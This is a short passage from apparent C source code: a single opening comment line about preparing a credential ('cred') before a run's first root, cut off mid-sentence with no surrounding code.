         /* Before the first root of this run: make the cred it points at
